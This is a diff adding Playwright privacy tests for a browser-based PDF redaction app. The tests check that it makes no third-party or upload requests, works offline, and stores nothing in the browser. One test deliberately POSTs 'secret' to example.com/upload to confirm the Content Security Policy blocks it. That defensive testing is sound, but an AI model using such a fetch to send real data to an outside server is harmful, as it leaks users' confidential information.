@@ -1,0 +1,74 @@
+/**
+ * Network privacy tests. These check the security claim directly:
+ * while a user opens and views a confidential PDF, the page makes no request
+ * to any other origin, never sends data (no POST/PUT), and the browser's
+ * Content Security Policy blocks any attempt to do so.
+ */
+import { expect, test, type Request } from '@playwright/test';
+import { FAKE } from '../../scripts/fixture-values.ts';
+import { collectCspViolations, expectPageRendered, openFixture } from './helpers.ts';
+
+test('viewing a PDF with sensitive data makes no third-party or upload requests', async ({ page, baseURL }) => {
+  const requests: Request[] = [];
+  page.on('request', (r) => requests.push(r));
+  const csp = collectCspViolations(page);
+
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  await page.getByRole('button', { name: 'Zoom in' }).click();
+  await expectPageRendered(page, 1);
+
+  const origin = new URL(baseURL!).origin;
+  for (const r of requests) {
+    const url = new URL(r.url());
+    // blob: and data: URLs are in-memory, not network traffic.
+    if (url.protocol === 'blob:' || url.protocol === 'data:') continue;
+    expect(url.origin, `unexpected request to ${r.url()}`).toBe(origin);
+    expect(r.method(), `unexpected ${r.method()} to ${r.url()}`).toBe('GET');
+    const body = r.postData() ?? '';
+    expect(body).not.toContain(FAKE.pan);
+  }
+  expect(csp).toEqual([]);
+});
+
+test('the Content Security Policy blocks connections to other servers', async ({ page }) => {
+  await page.goto('/');
+  const result = await page.evaluate(async () => {
+    try {
+      await fetch('https://example.com/upload', { method: 'POST', body: 'secret' });
+      return 'sent';
+    } catch {
+      return 'blocked';
+    }
+  });
+  expect(result).toBe('blocked');
+});
+
+test('the app keeps working offline once loaded', async ({ page, context }) => {
+  await page.goto('/');
+  await expect(page.getByRole('heading', { name: 'Redact PDFs privately.' })).toBeVisible();
+  // Warm up the worker and PDF.js assets, as a user would by opening a first file.
+  await page.getByTestId('file-input').setInputFiles(
+    (await import('./helpers.ts')).fixturePath('01-one-page-text.pdf'),
+  );
+  await expectPageRendered(page, 1);
+  await page.getByRole('button', { name: 'Close' }).click();
+
+  await context.setOffline(true);
+  await page.getByTestId('file-input').setInputFiles((await import('./helpers.ts')).fixturePath('02-multi-page.pdf'));
+  await expectPageRendered(page, 1);
+  await expect(page.getByTestId('page-indicator')).toHaveText('Page 1 of 5');
+  await context.setOffline(false);
+});
+
+test('nothing about the document is stored in the browser', async ({ page }) => {
+  await openFixture(page, '05-fake-pii.pdf');
+  await expectPageRendered(page, 1);
+  const stored = await page.evaluate(async () => ({
+    local: localStorage.length,
+    session: sessionStorage.length,
+    cookies: document.cookie,
+    idb: (await indexedDB.databases()).length,
+  }));
+  expect(stored).toEqual({ local: 0, session: 0, cookies: '', idb: 0 });
+});
